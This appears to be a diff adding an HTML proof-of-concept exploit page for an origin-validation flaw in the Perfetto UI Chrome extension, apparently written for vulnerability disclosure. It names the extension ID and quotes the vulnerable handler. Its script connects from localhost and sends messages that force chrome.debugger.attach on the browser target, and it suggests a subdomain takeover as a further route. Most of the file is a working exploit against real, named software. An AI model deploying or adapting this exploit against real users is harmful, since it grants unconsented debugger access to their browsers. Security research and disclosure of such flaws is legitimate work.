@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<!--
+  PoC: Perfetto UI Chrome Extension — Unauthorized GetCategories
+  Extension ID: lfmkphfpdbjijhpomgecfikhfohaoine
+  CVE-Candidate: Missing origin/sender validation in onUIMessage handler
+
+  Impact: Any page on localhost (or *.perfetto.dev) can connect to the extension
+  and trigger chrome.debugger.attach({ targetId: 'browser' }) without user consent,
+  exposing Chrome DevTools Protocol access.
+
+  Attack surface confirmed: onUIMessage (line 78585) does NOT check port.sender.url.
+  Commands: EnableTracing, GetCategories, GetTrackEventDescriptor, GetTraceStats,
+            ReadBuffers, DisableTracing, FreeBuffers
+
+  Run from: http://localhost:PORT/this_file.html
+  (Also exploitable from https://<any>.perfetto.dev if subdomain takeover is possible)
+-->
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>PoC: Perfetto UI — Unauthorized GetCategories (Debugger Attach)</title>
+  <style>
+    body { font-family: monospace; background: #1a1a2e; color: #e0e0e0; padding: 20px; }
+    h1 { color: #ff6b6b; }
+    h2 { color: #ffd93d; }
+    .step { background: #16213e; border-left: 3px solid #0f3460; padding: 10px; margin: 10px 0; }
+    .success { border-color: #4ecca3; color: #4ecca3; }
+    .error { border-color: #ff6b6b; color: #ff6b6b; }
+    .info { border-color: #ffd93d; color: #ffd93d; }
+    pre { background: #0d0d0d; padding: 10px; overflow-x: auto; color: #a8ff78; }
+    button { background: #e94560; color: white; border: none; padding: 10px 20px;
+             cursor: pointer; font-size: 14px; margin: 5px; border-radius: 4px; }
+    button:hover { background: #c73652; }
+    #output { max-height: 400px; overflow-y: auto; }
+  </style>
+</head>
+<body>
+  <h1>🔴 PoC: Perfetto UI — Unauthorized GetCategories</h1>
+  <h2>Bug: Missing Origin Validation in onUIMessage (line 78585)</h2>
+
+  <div class="step info">
+    <strong>Attack:</strong> This page (running on <code>localhost</code>) connects to the
+    Perfetto UI extension WITHOUT any validation. The extension's <code>onUIMessage</code>
+    handler NEVER checks <code>port.sender.url</code> or <code>port.sender.origin</code>.
+    <br><br>
+    Sending <code>GetCategories</code> forces <code>chrome.debugger.attach({ targetId: 'browser' })</code>
+    and returns the list of trace categories — proving live debugger access to the browser.
+  </div>
+
+  <div class="step">
+    <strong>Vulnerable code (chrome_extension_bundle.js):</strong>
+    <pre>
+// Line 78580-78583 — No origin check on connect:
+chrome.runtime.onConnectExternal.addListener((port) => {
+    chromeTraceController = new ChromeTracingController(port); // ← global overwrite
+    port.onMessage.addListener(onUIMessage);
+});
+
+// Line 78585-78598 — No sender validation:
+function onUIMessage(message, port) {  // ← port.sender NEVER checked
+    if (message.method === 'ExtensionVersion') { ... }
+    const requestDataArray = message.requestData
+        ? binaryDecode(message.requestData)
+        : new Uint8Array();
+    chromeTraceController.handleCommand(message.method, requestDataArray); // ← direct exec
+}
+    </pre>
+  </div>
+
+  <button onclick="runAttack()">▶ Run Attack: GetCategories (Triggers Debugger Attach)</button>
+  <button onclick="runVersionCheck()">▶ Step 1 Only: ExtensionVersion Check</button>
+  <button onclick="clearOutput()">Clear</button>
+
+  <h2>Output:</h2>
+  <div id="output"></div>
+
+  <script>
+    const EXTENSION_ID = 'lfmkphfpdbjijhpomgecfikhfohaoine';
+    let port = null;
+
+    function log(msg, type = 'info') {
+      const div = document.createElement('div');
+      div.className = `step ${type}`;
+      div.innerHTML = `[${new Date().toISOString()}] ${msg}`;
+      document.getElementById('output').prepend(div);
+    }
+
+    function clearOutput() {
+      document.getElementById('output').innerHTML = '';
+    }
+
+    function runVersionCheck() {
+      log('Attempting to connect to Perfetto UI extension...', 'info');
+
+      try {
+        port = chrome.runtime.connect(EXTENSION_ID);
+        log('✅ Connected! Port established — no origin check triggered.', 'success');
+
+        port.onMessage.addListener((msg) => {
+          log(`📨 Response received: <pre>${JSON.stringify(msg, null, 2)}</pre>`, 'success');
+        });
+
+        port.onDisconnect.addListener(() => {
+          const err = chrome.runtime.lastError;
+          if (err) {
+            log(`❌ Disconnected: ${err.message}`, 'error');
+          } else {
+            log('Port disconnected.', 'info');
+          }
+        });
+
+        // ExtensionVersion requires no authentication, no proto
+        port.postMessage({ method: 'ExtensionVersion' });
+        log('📤 Sent: { method: "ExtensionVersion" } — awaiting response...', 'info');
+
+      } catch(e) {
+        log(`❌ Error: ${e.message}`, 'error');
+        log('Make sure you are running from http://localhost:PORT/ and extension is installed.', 'info');
+      }
+    }
+
+    function runAttack() {
+      log('=== ATTACK: Unauthorized GetCategories ===', 'info');
+      log('This forces chrome.debugger.attach({ targetId: "browser" })', 'info');
+
+      try {
+        if (!port) {
+          port = chrome.runtime.connect(EXTENSION_ID);
+          log('✅ Connected to extension (no origin check).', 'success');
+        }
+
+        port.onMessage.addListener((msg) => {
+          if (msg.type === 'GetCategoriesResponse') {
+            log(`🎯 <strong>DEBUGGER ACCESS CONFIRMED!</strong>`, 'success');
+            log(`Categories received (${msg.categories?.length || 0} categories):
+              <pre>${JSON.stringify(msg.categories?.slice(0, 20), null, 2)}${msg.categories?.length > 20 ? '\n... (truncated)' : ''}</pre>`, 'success');
+            log('The extension attached chrome.debugger to the browser target and fetched categories.', 'success');
+          } else if (msg.type === 'ErrorResponse') {
+            log(`⚠️ Error from extension: ${msg.error}`, 'error');
+          } else {
+            log(`📨 Response: <pre>${JSON.stringify(msg, null, 2)}</pre>`, 'info');
+          }
+        });
+
+        port.onDisconnect.addListener(() => {
+          const err = chrome.runtime.lastError;
+          if (err) log(`❌ Disconnected: ${err.message}`, 'error');
+        });
+
+        // GetCategories requires NO requestData, triggers chrome.debugger.attach
+        port.postMessage({ method: 'GetCategories' });
+        log('📤 Sent: { method: "GetCategories" }', 'info');
+        log('Extension will now call chrome.debugger.attach({ targetId: "browser" })...', 'info');
+
+      } catch(e) {
+        log(`❌ ${e.message}`, 'error');
+      }
+    }
+  </script>
+</body>
+</html>
